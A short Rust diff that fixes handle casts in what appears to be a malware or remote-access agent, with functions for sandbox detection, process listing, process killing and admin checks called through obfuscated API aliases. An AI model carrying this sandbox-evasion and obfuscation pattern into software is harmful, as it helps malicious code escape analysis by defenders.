@@ -445,7 +445,7 @@ fn detect_sandbox() -> bool {
                         if p32n(snap, pe_ptr) == 0 { break; }
                     }
                 }
-                windows_sys::Win32::Foundation::CloseHandle(snap as *mut std::ffi::c_void);
+                windows_sys::Win32::Foundation::CloseHandle(snap);
                 if proc_count < 30 { score += 3; }
             }
         }
@@ -770,7 +770,7 @@ fn builtin_ps() -> String {
                 if p32n(snap, pe_ptr) == 0 { break; }
             }
         }
-        windows_sys::Win32::Foundation::CloseHandle(snap as *mut std::ffi::c_void);
+        windows_sys::Win32::Foundation::CloseHandle(snap);
         return out;
     }
     #[cfg(not(target_os = "windows"))]
@@ -793,7 +793,7 @@ fn builtin_kill(pid_str: &str) -> String {
                 let h = op(0x0001, 0, pid); // PROCESS_TERMINATE
                 if h == 0 { return "err: access denied".into(); }
                 let r = tp(h, 1);
-                windows_sys::Win32::Foundation::CloseHandle(h as *mut std::ffi::c_void);
+                windows_sys::Win32::Foundation::CloseHandle(h);
                 if r != 0 { return "ok".into(); }
                 return "err: failed".into();
             }
@@ -1123,7 +1123,7 @@ fn is_admin() -> bool {
         let mut elevation: u32 = 0;
         let mut ret_len: u32 = 0;
         let r = gti(token, 20, &mut elevation as *mut u32 as *mut u8, 4, &mut ret_len);
-        windows_sys::Win32::Foundation::CloseHandle(token as *mut std::ffi::c_void);
+        windows_sys::Win32::Foundation::CloseHandle(token);
         return r != 0 && elevation != 0;
     }
     #[cfg(not(target_os = "windows"))]
